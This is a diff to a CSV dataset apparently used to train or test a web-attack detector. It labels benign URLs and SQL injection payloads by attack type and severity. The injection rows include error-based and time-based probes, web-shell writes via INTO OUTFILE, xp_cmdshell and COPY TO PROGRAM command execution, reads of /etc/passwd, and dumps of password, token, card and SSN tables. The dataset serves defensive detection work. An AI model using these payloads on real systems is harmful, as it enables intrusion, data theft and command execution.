@@ -2,43 +2,336 @@ payload,attack_type,base_severity
 /index.php?id=1,benign,0.0
 /index.php?id=10,benign,0.0
 /index.php?id=42&lang=es,benign,0.0
+/index.php?id=128&tab=details,benign,0.0
+/index.php?id=905&currency=EUR,benign,0.0
 /index.php?page=about,benign,0.0
+/index.php?page=terms-of-service,benign,0.0
+/index.php?page=privacy-policy,benign,0.0
 /index.php?cat=3&item=9,benign,0.0
+/index.php?cat=14&item=207&view=grid,benign,0.0
 /index.php?view=article&id=5,benign,0.0
+/index.php?view=guide&id=312&lang=en,benign,0.0
 /search?q=test,benign,0.0
 /search?q=wireless+headphones&page=1,benign,0.0
+/search?q=mechanical+keyboard+rgb&sort=rating,benign,0.0
+/search?q=running+shoes+size+42,benign,0.0
+/search?q=coffee+machine+espresso&page=3,benign,0.0
+/search?q=laptop+stand+aluminum,benign,0.0
+/search?q=noise+cancelling+earbuds,benign,0.0
+/search?q=usb+c+docking+station,benign,0.0
+/search?q=select+union+station+tickets,benign,0.0
+/search?q=drop+shipping+suppliers+europe,benign,0.0
+/search?q=how+to+update+password+in+settings,benign,0.0
+/search?q=alert+notification+sound+settings,benign,0.0
+/search?q=script+writing+screenplay+course,benign,0.0
+/search?q=executive+summary+template+2026,benign,0.0
+/search?q=where+to+buy+ergonomic+chair,benign,0.0
+/search?q=from+seville+to+madrid+train,benign,0.0
+/search?q=1+or+2+bedroom+apartment+rental,benign,0.0
+/search?q=having+trouble+with+order+delivery,benign,0.0
+/search?q=table+lamp+wooden+base,benign,0.0
+/search?q=cookie+recipe+chocolate+chip,benign,0.0
+/search?q=window+blinds+blackout+white,benign,0.0
+/search?q=document+scanner+portable,benign,0.0
+/search?q=shell+jacket+waterproof+mens,benign,0.0
+/search?q=ping+pong+table+outdoor,benign,0.0
+/search?q=cat+food+grain+free+salmon,benign,0.0
+/search?q=sleep+tracker+smart+ring,benign,0.0
+/search?q=delay+pedal+electric+guitar,benign,0.0
+/search?q=benchmark+graphics+card+2026,benign,0.0
 /login,benign,0.0
 /logout,benign,0.0
 /register,benign,0.0
+/forgot-password,benign,0.0
+/reset-password?lang=en,benign,0.0
+/account/login?redirect=%2Fdashboard,benign,0.0
+/auth/login?returnTo=%2Forders,benign,0.0
+/auth/logout?post_logout_redirect_uri=https%3A%2F%2Fapp.example.com%2Fgoodbye,benign,0.0
+/signin?locale=es-ES,benign,0.0
+/signup?plan=starter&billing=annual,benign,0.0
 /products?page=2,benign,0.0
+/products?page=14&limit=24,benign,0.0
 /products?category=electronics&sort=price_asc,benign,0.0
+/products?category=books&language=spanish&page=1,benign,0.0
+/products?brand=sony&in_stock=true,benign,0.0
+/products?min_price=50&max_price=250&sort=newest,benign,0.0
 /home,benign,0.0
 /about-us,benign,0.0
 /contact,benign,0.0
+/company/pricing,benign,0.0
+/company/features,benign,0.0
+/company/enterprise,benign,0.0
+/company/careers,benign,0.0
+/company/press,benign,0.0
+/company/security,benign,0.0
+/system/status,benign,0.0
+/support/help,benign,0.0
+/support/faq,benign,0.0
+/docs/getting-started,benign,0.0
+/docs/api-reference/authentication,benign,0.0
+/docs/guides/webhooks-setup,benign,0.0
+/blog/articles,benign,0.0
+/blog/2026/02/security-best-practices,benign,0.0
+/blog/2026/09/cloud-architecture-patterns,benign,0.0
+/blog/2026/11/zero-trust-identity-overview,benign,0.0
+/blog?tag=engineering&page=2,benign,0.0
+/blog?tag=script-writing&year=2026,benign,0.0
 /assets/main.css,benign,0.0
 /assets/app.js,benign,0.0
 /assets/vendor.bundle.min.js,benign,0.0
+/assets/fonts/inter-var.woff2,benign,0.0
+/assets/icons/sprite.svg,benign,0.0
 /static/css/style.css?v=1.2.4,benign,0.0
+/static/js/runtime.8f3a1c.js,benign,0.0
 /static/img/logo.svg,benign,0.0
+/static/img/hero-banner.webp,benign,0.0
+/_next/static/chunks/main-app-9f8a7b6c.js,benign,0.0
+/_next/static/chunks/pages/index-4d2e1a.js,benign,0.0
+/_next/static/css/7c8b9a0d1e2f3a4b.css,benign,0.0
+/build/assets/app-C8d9F2a1.js,benign,0.0
+/wp-content/themes/astra/assets/js/frontend.min.js?ver=4.6.0,benign,0.0
+/wp-includes/js/jquery/jquery.min.js?ver=3.7.1,benign,0.0
 /favicon.ico,benign,0.0
+/apple-touch-icon.png,benign,0.0
+/manifest.json,benign,0.0
 /robots.txt,benign,0.0
 /sitemap.xml,benign,0.0
+/sitemap-products-1.xml,benign,0.0
 /.well-known/security.txt,benign,0.0
 /.well-known/openid-configuration,benign,0.0
+/.well-known/jwks.json,benign,0.0
+/.well-known/apple-app-site-association,benign,0.0
+/.well-known/assetlinks.json,benign,0.0
 /beacon.gif?uid=abc123,benign,0.0
 /pixel.png?session=xyz,benign,0.0
 /analytics/collect?tid=UA-12345&cid=9876,benign,0.0
+/telemetry/v1/event?type=page_view&ts=1733072400,benign,0.0
+/metrics/client?app=web&env=prod&v=2.4.1,benign,0.0
 /api/v1/health,benign,0.0
+/api/v1/healthz,benign,0.0
+/api/v1/ready,benign,0.0
 /api/v1/status,benign,0.0
+/api/v1/version,benign,0.0
+/api/v1/config/public,benign,0.0
 /api/v1/products?limit=20&offset=0,benign,0.0
+/api/v1/products?limit=50&offset=100&sort=name,benign,0.0
+/api/v1/categories?include_counts=true,benign,0.0
 /api/v1/profile,benign,0.0
+/api/v1/profile/preferences,benign,0.0
 /api/v1/notifications?unread=true,benign,0.0
-/blog/2026/02/security-best-practices,benign,0.0
+/api/v1/notifications?page=1&per_page=15,benign,0.0
+/api/v1/projects/risk-radar-2026/runs/482,benign,0.0
+/api/v1/users/me/settings,benign,0.0
+/api/v1/orders/2026-11-88412/tracking,benign,0.0
+/api/v1/invoices/INV-2026-0084,benign,0.0
+/api/v1/tickets/550e8400-e29b-41d4-a716-446655440000,benign,0.0
+"/api/v2/catalog/items?fields=id,name,price,currency",benign,0.0
+/api/v2/catalog/products/SKU-88412,benign,0.0
+/api/v2/orders?filter[status]=shipped&sort=-created_at,benign,0.0
+/api/v2/orders?filter[category]=electronics&page[number]=2&page[size]=25,benign,0.0
+/api/v2/invoices?filter[currency]=EUR&filter[paid]=true,benign,0.0
+"/api/v2/tickets?filter[priority]=medium&include=assignee,comments",benign,0.0
+/api/v2/reports?from=2026-01-01&to=2026-11-30&granularity=month,benign,0.0
+/api/v2/search?q=category:laptops+AND+brand:lenovo&page=1,benign,0.0
+/api/v2/search?q=status:published+OR+status:archived&limit=10,benign,0.0
+/api/v1/ticker?callback=jQuery3710123456_1733000000&_=1733000001,benign,0.0
+/api/v1/rates?callback=handleExchangeRates,benign,0.0
+/embed/widget.js?cb=renderCatalogWidget,benign,0.0
+/telemetry/event?callback=onTrackComplete,benign,0.0
+/api/v1/feed?jsonp=parseFeedItems,benign,0.0
+/api/v1/weather?city=Seville&callback=updateWeatherCard,benign,0.0
+/oauth/authorize?response_type=code&client_id=web_client_01&redirect_uri=https%3A%2F%2Fapp.example.com%2Fcallback&scope=openid+profile+email&state=r8s9t0u1v2,benign,0.0
+/oauth/callback?code=4%2F0AfJohXn9K2mLpQrStUvWxYz1234567890&state=r8s9t0u1v2&scope=openid+profile+email,benign,0.0
+/oidc/callback?code=def50200a1b2c3d4e5f6&state=998877665544,benign,0.0
+/oidc/authorize?client_id=spa_portal&redirect_uri=https%3A%2F%2Fportal.example.com%2Fauth&nonce=n-0S6_WzA2Mj,benign,0.0
+/saml/acs?RelayState=https%3A%2F%2Fportal.example.com%2Fhome,benign,0.0
+/saml/sso?SAMLRequest=fZJfb9owFMW%2FSuQ3J84faIEKoi1U7aS20tR2D3tBJsGtxM46N1D26ecA&RelayState=%2Fdashboard,benign,0.0
+/verify-email?token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dozjgNryP4J3jVmNHl0w5N_XgL0n3I9PlFUP0THsR8U,benign,0.0
+/unsubscribe?token=8f9e0d1c2b3a4f5e6d7c8b9a0f1e2d3c&list=newsletter,benign,0.0
+/files/report.pdf?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=AKIAIOSFODNN7EXAMPLE%2F20261201%2Feu-west-1%2Fs3%2Faws4_request&X-Amz-Date=20261201T120000Z&X-Amz-Expires=3600&X-Amz-SignedHeaders=host&X-Amz-Signature=7b8c9d0e1f2a3b4c5d6e7f8a9b0c1d2e,benign,0.0
+/media/avatars/user-991.jpg?width=256&height=256&quality=85&format=webp,benign,0.0
+/documents/download?file=Q4_Financial_Report_2026.pdf,benign,0.0
+/documents/download?file=user-manual-v3.2.pdf,benign,0.0
+/api/files?name=invoice-1042.xlsx,benign,0.0
+/api/attachments/export.csv?format=utf8&header=true,benign,0.0
+/reports/export.csv?delimiter=comma&encoding=utf-8&year=2026,benign,0.0
+"/graphql?query=query+GetProduct($id:ID!){product(id:$id){id,name,price}}",benign,0.0
+"/graphql?query=query+ListCategories{categories{id,slug,title}}",benign,0.0
+"/graphql?query=query+CurrentUser{me{id,email,displayName}}",benign,0.0
+"/graphql?query=query+GetOrderSummary($ref:String!){order(ref:$ref){status,total}}",benign,0.0
 /orders/history?year=2026,benign,0.0
-/dashboard/overview,benign,0.0
-/settings/preferences,benign,0.0
+/orders/history?year=2025&status=completed,benign,0.0
+/app/dashboard/overview,benign,0.0
+/app/dashboard/analytics?range=30d,benign,0.0
+/app/settings/preferences,benign,0.0
+/app/settings/notifications,benign,0.0
+/app/settings/billing,benign,0.0
+/app/settings/team,benign,0.0
 /en/catalog/item-detail?sku=AB1234,benign,0.0
+/es/catalogo/detalle?sku=XY9876&color=negro,benign,0.0
 /cart/summary,benign,0.0
+/cart/items?currency=USD,benign,0.0
+/checkout/shipping?country=ES&postal_code=41013,benign,0.0
+/checkout/payment?method=card,benign,0.0
+/support/tickets?status=open&page=1,benign,0.0
+/notifications/mark-read?id=4412,benign,0.0
+/cache/status?region=eu-west-1,benign,0.0
+/api/v1/bookings?date=2026-12-18&guests=2,benign,0.0
+/api/v1/locations?lat=37.3891&lon=-5.9845&radius=5km,benign,0.0
+/api/v1/translations?locale=es&ns=common,benign,0.0
+/api/v1/feature-flags?env=production,benign,0.0
+"/api/v1/currencies/rates?base=EUR&symbols=USD,GBP,JPY",benign,0.0
+/api/v1/reviews?product_id=504&sort=helpful&page=2,benign,0.0
+/api/v1/tags/popular?limit=15,benign,0.0
+/api/v1/events/upcoming?city=Seville,benign,0.0
+/api/v1/workspaces/default/members?role=viewer,benign,0.0
+/api/v1/projects/risk-radar/summary,benign,0.0
+/api/v1/audit-logs?page=1&limit=25&actor=system,benign,0.0
+/api/v1/webhooks/deliveries?status=200&limit=10,benign,0.0
+/api/v1/templates/default?lang=en,benign,0.0
+/api/v1/exports/status?job_id=job_88412,benign,0.0
+/api/v1/integrations/slack/status,benign,0.0
+/api/v1/departments?active=true,benign,0.0
+/api/v1/schedules?week=2026-W49,benign,0.0
+/api/v1/announcements?pinned=true,benign,0.0
+/api/v1/articles/getting-started-with-python,benign,0.0
+/api/v1/courses/401/lessons,benign,0.0
+/api/v1/playlists/featured?limit=12,benign,0.0
+/api/v1/podcasts/innosoft/episodes,benign,0.0
+/api/v1/comments?post_id=88&order=asc,benign,0.0
+/api/v1/bookmarks?folder=reading-list,benign,0.0
+/api/v1/messages/unread-count,benign,0.0
+/api/v1/devices/registered,benign,0.0
+/api/v1/sessions/current,benign,0.0
+/api/v1/consent/preferences,benign,0.0
+/api/v1/tax-rates?country=ES,benign,0.0
+/api/v1/shipping/methods?weight=1.5&country=ES,benign,0.0
+/api/v1/coupons/validate?code=WELCOME10,benign,0.0
+/api/v1/gift-cards/balance?last4=4821,benign,0.0
+/api/v1/loyalty/points,benign,0.0
+/api/v1/referrals/stats,benign,0.0
+/api/v1/surveys/active,benign,0.0
+/api/v1/changelog?limit=5,benign,0.0
+/api/v1/releases/latest,benign,0.0
+/api/v1/benchmarks/summary,benign,0.0
+/api/v1/clusters/eu-south-2/nodes,benign,0.0
+/api/v1/pipelines/runs?status=succeeded,benign,0.0
+/api/v1/datasets?visibility=public,benign,0.0
+/api/v1/models/active,benign,0.0
+/api/v1/alerts/summary?window=24h,benign,0.0
+/api/v1/dashboards/soc-overview,benign,0.0
+/api/v1/playbooks?category=phishing,benign,0.0
+/api/v1/reports/weekly?week=48,benign,0.0
+/api/v1/assets/inventory?type=workstation,benign,0.0
+/api/v1/certificates/expiring?days=30,benign,0.0
+/api/v1/domains/verified,benign,0.0
+/api/v1/keys/public,benign,0.0
+/api/v1/quotas/usage,benign,0.0
+/api/v1/subscriptions/current,benign,0.0
+/api/v1/payments/methods,benign,0.0
+/api/v1/receipts/2026-11-0042,benign,0.0
+/api/v1/refunds?status=processed,benign,0.0
+/api/v1/warehouses?country=ES,benign,0.0
+/api/v1/suppliers?verified=true,benign,0.0
+/api/v1/shipments/tracking?carrier=dhl&ref=9981273645,benign,0.0
+/api/v1/returns/eligibility?order_id=77412,benign,0.0
+/api/v1/storefront/navigation,benign,0.0
+/api/v1/storefront/banners?slot=top,benign,0.0
+/api/v1/recommendations?item_id=309&count=6,benign,0.0
+/api/v1/recently-viewed?limit=8,benign,0.0
+"/api/v1/compare?ids=101,102,103",benign,0.0
+/api/v1/availability?sku=SKU-9001&store=SEV-01,benign,0.0
+/api/v1/appointments?month=2026-12,benign,0.0
+/api/v1/calendar/holidays?country=ES&year=2026,benign,0.0
+/api/v1/contacts/export?format=vcard,benign,0.0
+/api/v1/groups?member=me,benign,0.0
+/api/v1/roles/permissions,benign,0.0
+/api/v1/organizations/current,benign,0.0
+/api/v1/invitations/pending,benign,0.0
+/api/v1/activity/feed?page=1,benign,0.0
+/api/v1/favorites?type=article,benign,0.0
+/api/v1/notes?tag=architecture,benign,0.0
+/api/v1/tasks?assigned_to=me&completed=false,benign,0.0
+/api/v1/milestones?quarter=Q4,benign,0.0
+/api/v1/sprints/current/board,benign,0.0
+/api/v1/issues?state=open&label=enhancement,benign,0.0
+/api/v1/pull-requests?state=merged&limit=10,benign,0.0
+/api/v1/commits?branch=main&per_page=20,benign,0.0
+/api/v1/branches?protected=true,benign,0.0
+/api/v1/workflows/status,benign,0.0
+/api/v1/environments/staging,benign,0.0
+/api/v1/deployments?limit=5,benign,0.0
+/api/v1/services/dependencies,benign,0.0
+/api/v1/endpoints/catalog,benign,0.0
+/api/v1/schemas/openapi.json,benign,0.0
+/api/v1/sdk/downloads,benign,0.0
+/api/v1/partners/directory,benign,0.0
+/api/v1/case-studies?industry=fintech,benign,0.0
+/api/v1/webinars/upcoming,benign,0.0
+/api/v1/whitepapers?topic=cloud-security,benign,0.0
+/api/v1/newsroom?year=2026,benign,0.0
+/api/v1/investors/filings,benign,0.0
+/api/v1/sustainability/report-2026,benign,0.0
+/api/v1/accessibility/statement,benign,0.0
+/api/v1/legal/gdpr-compliance,benign,0.0
+/api/v1/legal/cookie-policy,benign,0.0
+/api/v1/help/articles/getting-started,benign,0.0
+/api/v1/help/categories,benign,0.0
+/api/v1/feedback/submitted,benign,0.0
+/api/v1/chat/history?limit=20,benign,0.0
+/api/v1/uploads/presign?content_type=image%2Fpng,benign,0.0
+/api/v1/images/thumbnails/400x300/banner.jpg,benign,0.0
+/api/v1/videos/1092/captions?lang=en,benign,0.0
+/api/v1/audio/podcasts/episode-12.mp3,benign,0.0
+/api/v1/maps/tiles/14/7921/6354.png,benign,0.0
+/api/v1/geocode?address=Avenida+Reina+Mercedes+Sevilla,benign,0.0
+/api/v1/timezone?lat=37.38&lon=-5.98,benign,0.0
+/api/v1/weather/forecast?days=5&units=metric,benign,0.0
+/api/v1/stocks/quote?symbol=MSFT,benign,0.0
+/api/v1/news/headlines?country=es&category=technology,benign,0.0
+/api/v1/books?author=Cervantes&limit=10,benign,0.0
+/api/v1/movies/popular?page=1,benign,0.0
+/api/v1/recipes?cuisine=mediterranean&max_time=30,benign,0.0
+/api/v1/workouts/plan?level=intermediate,benign,0.0
+/api/v1/hotels/search?city=Tokyo&checkin=2026-09-18&checkout=2026-09-25,benign,0.0
+/api/v1/flights/status?flight=IB3841,benign,0.0
+/api/v1/trains/timetable?origin=Sevilla&destination=Cordoba,benign,0.0
+/api/v1/parking/availability?zone=centro,benign,0.0
+/api/v1/transit/routes?line=L1,benign,0.0
+/api/v1/museums/tickets?date=2026-12-05,benign,0.0
+/api/v1/restaurants/menu?id=44,benign,0.0
+/api/v1/reviews/summary?entity=hotel_88,benign,0.0
+/api/v1/polls/current/results,benign,0.0
+/api/v1/contests/rules,benign,0.0
+/api/v1/badges/earned,benign,0.0
+/api/v1/leaderboards/monthly?top=10,benign,0.0
+/api/v1/achievements/unlocked,benign,0.0
+/api/v1/settings/theme?mode=dark,benign,0.0
+/api/v1/settings/language?code=es,benign,0.0
+/api/v1/settings/timezone?tz=Europe%2FMadrid,benign,0.0
+/api/v1/profile/avatar,benign,0.0
+/api/v1/profile/security/2fa-status,benign,0.0
+/api/v1/profile/api-tokens,benign,0.0
+/api/v1/profile/connected-apps,benign,0.0
+/api/v1/billing/invoices?year=2026,benign,0.0
+/api/v1/billing/usage?month=11,benign,0.0
+/api/v1/billing/plans,benign,0.0
+/api/v1/support/faq?topic=billing,benign,0.0
+/api/v1/status/components,benign,0.0
+/api/v1/status/incidents?limit=3,benign,0.0
+/shop/electronics/laptops?brand=dell&ram=32gb,benign,0.0
+/shop/apparel/jackets?color=navy&size=L,benign,0.0
+/portal/projects/alpha/overview,benign,0.0
+/portal/teams/soc-tier1/shifts,benign,0.0
+/account/orders/receipt?order_ref=ORD-99281,benign,0.0
+/account/notifications/preferences?channel=email,benign,0.0
+/help/articles/how-to-export-reports,benign,0.0
+/help/articles/understanding-billing-cycles,benign,0.0
+/community/discussions/latest?page=2,benign,0.0
+/events/2026/annual-summit/agenda,benign,0.0
+"/graphql?query=query+GetUser($userId:ID!){user(id:$userId){id,email,profile{displayName}}}",benign,0.0
+"/graphql?query={viewer{login,organizations(first:5){nodes{name}}}}",benign,0.0
+"/graphql?query=query+ListOrders($status:String){orders(status:$status){id,total,items{sku,qty}}}",benign,0.0
 UNION SELECT,sql_injection_basic,0.7
 ' OR '1'='1,sql_injection_basic,0.7
 ' OR 1=1--,sql_injection_basic,0.7
@@ -49,6 +342,54 @@ id=1%20OR%201=1--,sql_injection_basic,0.7
 /products?id=1' OR '1'='1'--,sql_injection_basic,0.7
 /login?user=admin' OR 1=1#,sql_injection_basic,0.7
 "/api/items?category=books' UNION SELECT 1,2,3,4--",sql_injection_basic,0.7
+/article.php?id=10 AND 1=1,sql_injection_basic,0.7
+/article.php?id=10 AND 1=2,sql_injection_basic,0.7
+/item?id=5' AND 'a'='a,sql_injection_basic,0.7
+/item?id=5' AND 'a'='b,sql_injection_basic,0.7
+/users?id=1 OR 2>1--,sql_injection_basic,0.7
+/catalog?cat=1' OR 'x'='x,sql_injection_basic,0.7
+/news?id=99 OR TRUE--,sql_injection_basic,0.7
+/page?id=1) OR (1=1--,sql_injection_basic,0.7
+/detail?id=1')) OR (('1'='1,sql_injection_basic,0.7
+"/shop?prod=7"" OR ""1""=""1""--",sql_injection_basic,0.7
+/view?id=1%27%20OR%20%271%27%3D%271,sql_injection_basic,0.7
+/view?id=1%27%20UNION%20SELECT%20NULL%2CNULL--,sql_injection_basic,0.7
+/search?q=test' OR 1=1 LIMIT 1--,sql_injection_basic,0.7
+/profile?uid=42 ORDER BY 1--,sql_injection_basic,0.7
+/profile?uid=42 ORDER BY 10--,sql_injection_basic,0.7
+/profile?uid=42 ORDER BY 25#,sql_injection_basic,0.7
+"/api/products?id=-1 UNION SELECT 1,2,3,4,5--",sql_injection_basic,0.7
+"/api/products?id=-1 UNION ALL SELECT NULL,NULL,NULL--",sql_injection_basic,0.7
+"/blog?post=12' UNION SELECT 'a','b','c'--",sql_injection_basic,0.7
+/events?id=3' OR 1=1 /*,sql_injection_basic,0.7
+/store?id=8'/**/OR/**/1=1--,sql_injection_basic,0.7
+"/store?id=8'/**/UNION/**/SELECT/**/1,2,3--",sql_injection_basic,0.7
+/account?id=1' AND 1=1#,sql_injection_basic,0.7
+/account?id=1' AND 1=0#,sql_injection_basic,0.7
+/orders?id=100' OR '1'='1' /*,sql_injection_basic,0.7
+/login?username=admin' OR '1'='1' --&password=x,sql_injection_basic,0.7
+/auth?email=test@test.com' OR 1=1--,sql_injection_basic,0.7
+/reports?id=2' HAVING 1=1--,sql_injection_basic,0.7
+"/reports?id=2' GROUP BY 1,2,3--",sql_injection_basic,0.7
+/api/v1/items?sort=name' OR '1'='1,sql_injection_basic,0.7
+"/api/v1/filter?type=all' UNION SELECT 1,2--",sql_injection_basic,0.7
+"/members?id=15' AND SUBSTRING('abc',1,1)='a'--",sql_injection_basic,0.7
+"/members?id=15' AND ASCII(SUBSTRING('abc',1,1))=97--",sql_injection_basic,0.7
+/posts?id=7' AND LENGTH('test')=4--,sql_injection_basic,0.7
+/gallery?album=1' OR 1 LIKE 1--,sql_injection_basic,0.7
+/faq?id=4' OR '1' LIKE '1,sql_injection_basic,0.7
+/tickets?id=12' XOR 1=1--,sql_injection_basic,0.7
+/tickets?id=12' || '1'='1,sql_injection_basic,0.7
+/invoices?num=50' && '1'='1,sql_injection_basic,0.7
+"/directory?dept=it' uNiOn sElEcT 1,2,3--",sql_injection_basic,0.7
+"/directory?dept=it'%20uNiOn%20aLl%20sElEcT%201,2,3,4--",sql_injection_basic,0.7
+/cms/page?id=1%2527%2520OR%25201%253D1--,sql_injection_basic,0.7
+/booking?ref=10' OR 3*2=6--,sql_injection_basic,0.7
+/booking?ref=10' AND 5-1=4--,sql_injection_basic,0.7
+"/v1/customers?id=1' UNION SELECT 1,2,3,4,5,6#",sql_injection_basic,0.7
+/v1/customers?id=0' OR '1'='1' LIMIT 1#,sql_injection_basic,0.7
+/legacy/view.asp?id=12' OR 1=1--,sql_injection_basic,0.7
+"/legacy/list.jsp?cat=4' UNION SELECT NULL,NULL,NULL,NULL--",sql_injection_basic,0.7
 UNION SELECT @@version,sql_injection_advanced,0.85
 "' UNION SELECT username,password FROM users--",sql_injection_advanced,0.85
 "/index.php?id=1%20UNION%20SELECT%20username,password%20FROM%20users--",sql_injection_advanced,0.85
@@ -59,6 +400,52 @@ UNION SELECT @@version,sql_injection_advanced,0.85
 "/index.php?id=-1 UNION SELECT table_name,column_name FROM information_schema.columns--",sql_injection_advanced,0.85
 /api/users?id=1; DROP TABLE users--,sql_injection_advanced,0.85
 /search?q=' UNION SELECT group_concat(schema_name) FROM information_schema.schemata--,sql_injection_advanced,0.85
+"/index.php?id=-1 UNION SELECT table_name,NULL FROM information_schema.tables WHERE table_schema=database()--",sql_injection_advanced,0.85
+"/products?id=1 UNION SELECT column_name,data_type FROM information_schema.columns WHERE table_name='users'--",sql_injection_advanced,0.85
+"/item?id=1' UNION SELECT user,authentication_string FROM mysql.user--",sql_injection_advanced,0.85
+"/item?id=1' UNION SELECT usename,passwd FROM pg_shadow--",sql_injection_advanced,0.85
+"/api/orders?id=1' UNION SELECT name,password_hash FROM sys.sql_logins--",sql_injection_advanced,0.85
+"/view?id=1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT version()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",sql_injection_advanced,0.85
+"/view?id=1' AND extractvalue(1,concat(0x7e,(SELECT group_concat(username,0x3a,password) FROM users)))--",sql_injection_advanced,0.85
+"/view?id=1' AND updatexml(1,concat(0x7e,(SELECT @@datadir)),1)--",sql_injection_advanced,0.85
+/detail?id=1' AND 1=CAST((SELECT version()) AS INT)--,sql_injection_advanced,0.85
+"/detail?id=1' AND 1=CONVERT(int,(SELECT @@version))--",sql_injection_advanced,0.85
+"/detail?id=1' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version WHERE rownum=1))--",sql_injection_advanced,0.85
+"/news?id=1' UNION SELECT '<?php system($_GET[""c""]); ?>',NULL INTO OUTFILE '/var/www/html/shell.php'--",sql_injection_advanced,0.85
+/news?id=1' UNION SELECT 0x3c3f7068702073797374656d28245f4745545b2763275d293b3f3e INTO DUMPFILE '/var/www/shell.php'--,sql_injection_advanced,0.85
+/api/users?id=1; EXEC xp_cmdshell('whoami')--,sql_injection_advanced,0.85
+"/api/users?id=1; EXEC sp_configure 'show advanced options',1; RECONFIGURE--",sql_injection_advanced,0.85
+"/api/users?id=1; INSERT INTO users(username,password,role) VALUES('attacker','hacked','admin')--",sql_injection_advanced,0.85
+/api/users?id=1; UPDATE users SET role='admin' WHERE username='guest'--,sql_injection_advanced,0.85
+/api/users?id=1; TRUNCATE TABLE audit_logs--,sql_injection_advanced,0.85
+"/catalog?id=-1 UNION SELECT sqlite_version(),sql FROM sqlite_master WHERE type='table'--",sql_injection_advanced,0.85
+"/catalog?id=-1 UNION SELECT tbl_name,sql FROM sqlite_master--",sql_injection_advanced,0.85
+"/shop?id=1' UNION SELECT current_database(),current_user,inet_server_addr()--",sql_injection_advanced,0.85
+"/shop?id=1' UNION SELECT pg_read_file('/etc/passwd'),NULL--",sql_injection_advanced,0.85
+/shop?id=1'; COPY (SELECT '') TO PROGRAM 'id'--,sql_injection_advanced,0.85
+"/portal?id=1' UNION SELECT username,email,password FROM admin_users--",sql_injection_advanced,0.85
+"/portal?id=1' UNION SELECT access_token,refresh_token FROM oauth_tokens--",sql_injection_advanced,0.85
+"/portal?id=1' UNION SELECT api_key,secret_key FROM api_credentials--",sql_injection_advanced,0.85
+"/api/v1/invoices?id=-1%20UNION%20SELECT%20card_number,cvv,expiry%20FROM%20payment_cards--",sql_injection_advanced,0.85
+"/api/v1/customers?id=-1' UNION SELECT ssn,dob,address FROM pii_records--",sql_injection_advanced,0.85
+"/report?id=1' AND (SELECT * FROM (SELECT(CONCAT(0x7e,@@hostname,0x7e)))a)--",sql_injection_advanced,0.85
+"/report?id=1' AND JSON_KEYS((SELECT CONVERT((SELECT CONCAT(0x7e,user(),0x7e)) USING utf8)))--",sql_injection_advanced,0.85
+"/search?q=' UNION SELECT NULL,LOAD_FILE(0x2f6574632f706173737764)--",sql_injection_advanced,0.85
+"/login?user=admin' UNION SELECT 1,'$2b$12$abcdefghijklmnopqrstuuABCDEFGHIJKLMNOPQRSTUVWXYZ012','admin'--",sql_injection_advanced,0.85
+"/api/items?cat=1' UNION SELECT table_schema,table_name FROM information_schema.tables--",sql_injection_advanced,0.85
+"/api/items?cat=1' UNION SELECT grantee,privilege_type FROM information_schema.user_privileges--",sql_injection_advanced,0.85
+/profile?id=1' AND EXP(~(SELECT * FROM (SELECT user())x))--,sql_injection_advanced,0.85
+"/profile?id=1' AND GTID_SUBSET(CONCAT(0x7e,(SELECT database()),0x7e),1)--",sql_injection_advanced,0.85
+"/v2/records?id=1' UNION SELECT banner,NULL FROM v$version--",sql_injection_advanced,0.85
+"/v2/records?id=1' UNION SELECT username,password FROM dba_users--",sql_injection_advanced,0.85
+"/v2/records?id=1' UNION SELECT name,value FROM v$parameter--",sql_injection_advanced,0.85
+/legacy/order.aspx?id=1'; DECLARE @q VARCHAR(8000); SET @q=0x77686f616d69; EXEC(@q)--,sql_injection_advanced,0.85
+"/legacy/order.aspx?id=1' UNION SELECT table_name,column_name FROM information_schema.columns--",sql_injection_advanced,0.85
+"/export?id=1' UNION SELECT concat_ws(0x3a,user,host,password) FROM mysql.user--",sql_injection_advanced,0.85
+"/export?id=1' UNION SELECT schema_name,default_character_set_name FROM information_schema.schemata--",sql_injection_advanced,0.85
+/view?id=1%27%20UNION%20SELECT%20username%2Cpassword%20FROM%20users--,sql_injection_advanced,0.85
+/view?id=1%2527%2520UNION%2520SELECT%2520@@version%2Cuser()--,sql_injection_advanced,0.85
+"/api/v1/accounts?id=-1/**/UNION/**/SELECT/**/email,password_hash/**/FROM/**/accounts--",sql_injection_advanced,0.85
 ' OR sleep(5)#,sql_injection_timebased,0.85
 "' OR benchmark(5000000,md5(1))--",sql_injection_timebased,0.85
 "' AND if(1=1,sleep(10),0)--",sql_injection_timebased,0.85
@@ -67,6 +454,53 @@ UNION SELECT @@version,sql_injection_advanced,0.85
 /index.php?id=1' WAITFOR DELAY '0:0:5'--,sql_injection_timebased,0.85
 /api/orders?id=1 AND pg_sleep(5)--,sql_injection_timebased,0.85
 /products?id=1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--,sql_injection_timebased,0.85
+/index.php?id=1' AND SLEEP(5)--,sql_injection_timebased,0.85
+"/index.php?id=1"" AND SLEEP(5)--",sql_injection_timebased,0.85
+/index.php?id=1) AND SLEEP(5)--,sql_injection_timebased,0.85
+/index.php?id=1')) AND SLEEP(5)--,sql_injection_timebased,0.85
+/products?id=1' OR SLEEP(10)#,sql_injection_timebased,0.85
+"/products?id=1' AND IF(SUBSTRING(database(),1,1)='a',SLEEP(5),0)--",sql_injection_timebased,0.85
+"/products?id=1' AND IF(ASCII(SUBSTRING((SELECT user()),1,1))>100,SLEEP(5),0)--",sql_injection_timebased,0.85
+/api/orders?id=1'; SELECT pg_sleep(5)--,sql_injection_timebased,0.85
+/api/orders?id=1' AND 1=(SELECT 1 FROM pg_sleep(5))--,sql_injection_timebased,0.85
+/api/orders?id=1' AND (SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--,sql_injection_timebased,0.85
+"/api/orders?id=1' AND (SELECT CASE WHEN (SUBSTRING(current_user,1,1)='p') THEN pg_sleep(5) ELSE pg_sleep(0) END)--",sql_injection_timebased,0.85
+/account?id=1'; WAITFOR DELAY '0:0:10'--,sql_injection_timebased,0.85
+/account?id=1' IF (1=1) WAITFOR DELAY '0:0:5'--,sql_injection_timebased,0.85
